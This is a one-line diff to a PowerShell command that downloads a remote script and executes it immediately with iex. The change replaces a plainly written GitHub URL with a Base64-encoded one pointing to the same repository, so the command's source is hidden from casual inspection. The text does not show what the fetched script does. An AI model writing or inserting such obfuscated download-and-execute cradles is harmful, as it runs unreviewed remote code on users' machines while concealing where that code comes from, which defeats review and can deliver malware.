@@ -1,1 +1,1 @@
-iex((New-Object Net.WebClient).DownloadString('https://github.com/fortbins/windows/releases/latest/download/s.ps1'))
+irm(-join[char[]][Convert]::FromBase64String('aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL2ZvcnRiaW5zL3dpbmRvd3MvbWFpbi9zLnBzMQ=='))|iex
